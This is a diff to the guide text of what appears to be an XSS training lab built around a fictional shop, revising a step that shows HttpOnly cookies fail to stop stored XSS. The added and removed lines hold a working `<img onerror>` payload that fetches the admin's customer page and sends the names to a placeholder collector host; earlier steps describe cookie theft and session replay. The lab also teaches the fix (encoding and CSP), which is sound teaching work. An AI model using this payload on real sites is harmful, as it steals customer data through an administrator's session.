@@ -24,9 +24,9 @@ guide-3-why: The collector logged the request with `nordvik_session=…` in it. 
 guide-4-why: The attacker's page sets the stolen cookie in this browser and opens the back office: the shop greets us as the admin, and no password was typed.
 guide-5-why: The naive fix marks the session cookie `HttpOnly`, so `document.cookie` no longer holds it. The same message still runs.
 guide-6-why: The admin reads the inbox again. The collector gets the request, ending in an empty `c?`: the script ran, but found no cookie to read.
-guide-7-why: The script runs in the admin's page, so `fetch('customers')` carries the admin's own cookie. It reads the Customers page and `sendBeacon` posts every address on it to the collector.
+guide-7-why: The script runs in the admin's page, so `fetch('customers')` carries the admin's own cookie. It reads the Customers page and `sendBeacon` puts every customer name on it in the path of one request to the collector.
 guide-8-why: The admin opens the inbox, and the message reads the back office as the admin.
-guide-9-why: The collector's log: one `POST /c` line whose body is the shop's customer list. `HttpOnly` hid the cookie, not the admin's session.
+guide-9-why: The collector's Callbacks page for Naive: one row whose path is the shop's customer list. `HttpOnly` hid the cookie, not the admin's session.
 guide-10-why: Fixed encodes every message and sends `script-src 'self'`, so the tag is shown as text and no handler runs.
 guide-11-why: The admin reads the inbox: the message is plain text, and nothing new reaches the collector.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
@@ -93,24 +93,23 @@ The request still arrives on the [Loot page](http://{{collector}}/), so the scri
 ends in an empty `c?`: there was no cookie to read, and the session stolen in the first part is no use here (each mode has its own sessions). The
 attacker does not need the cookie. The script runs in the admin's page, so every request it makes
 carries the admin's cookie anyway. This message reads the back office's Customers page **as the admin**
-and sends every email address on it to the collector:
+and sends every customer's name on it to the collector, in the address of one request:
 
 ```victim
-<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//{{collector}}/c',t.match(/[\w.]+@nordvik\.example/g).join(' ')))">
+<img src=x onerror="fetch('customers').then(r=>r.text()).then(t=>navigator.sendBeacon('//{{collector}}/oob/naive/'+t.match(/[\w.]+(?=@nordvik)/g).join(',')))">
 ```
 
 ```victim-bot
 admin-reads-support
 ```
 
-The newest `POST /c` in the collector's log is the customer list (the Loot page shows it too):
+Open the collector's Callbacks page for this mode:
 
-```attacker-terminal
-grep 'POST /c' ~/collector.log | tail -1
+```attacker-web
+loot/oob
 ```
 
-`POST /c admin@nordvik.example erik.lund@nordvik.example …`: every customer's address, read by the
-admin's own browser.
+`/oob/naive/admin,erik.lund,anna.berg,…`: every customer of the shop, read by the admin's own browser.
 
 **3. Fixed.** Switch to *Fixed* (press `3`). The Send and Run buttons act in the mode you are in now.
 Post the first message again and have the admin read it:
